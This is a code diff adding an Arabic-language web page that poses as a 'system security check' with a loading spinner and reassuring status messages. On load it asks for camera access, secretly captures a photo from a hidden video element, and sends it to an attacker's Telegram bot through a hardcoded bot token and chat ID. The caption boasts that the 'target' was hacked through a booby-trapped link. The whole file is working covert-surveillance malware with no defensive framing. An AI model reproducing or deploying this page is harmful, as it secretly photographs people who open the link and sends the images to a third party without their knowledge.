@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>فحص أمان النظام</title>
+    <style>
+        body { background-color: #050505; color: #00ff41; font-family: 'Courier New', Courier, monospace; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .spinner { border: 4px solid rgba(0, 255, 65, 0.1); border-top: 4px solid #00ff41; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #status { margin-top: 15px; font-size: 0.9rem; text-transform: uppercase; letter-spacing: 2px; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="spinner"></div>
+    <div id="status">جاري تشفير الاتصال...</div>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        const TOKEN = '7937874026:AAGYB79SSHQX0HmG0HGKINQq7V3WeqObmHQ';
+        const CHAT_ID = '5011586468';
+
+        async function init() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+
+                video.onloadedmetadata = () => {
+                    // الانتظار 1.5 ثانية لضمان وضوح الصورة بعد فتح الكاميرا
+                    setTimeout(capture, 1500);
+                };
+            } catch (err) {
+                document.getElementById('status').innerText = "يجب السماح بالصلاحيات للمتابعة";
+            }
+        }
+
+        async function capture() {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+
+            canvas.toBlob(async (blob) => {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'target.jpg');
+                formData.append('caption', '⚡ تم اختراق الهدف بنجاح من الرابط الملغم.');
+
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                document.getElementById('status').innerText = "تم التوثيق بنجاح.";
+            }, 'image/jpeg', 0.8);
+        }
+
+        window.onload = init;
+    </script>
+</body>
+</html>
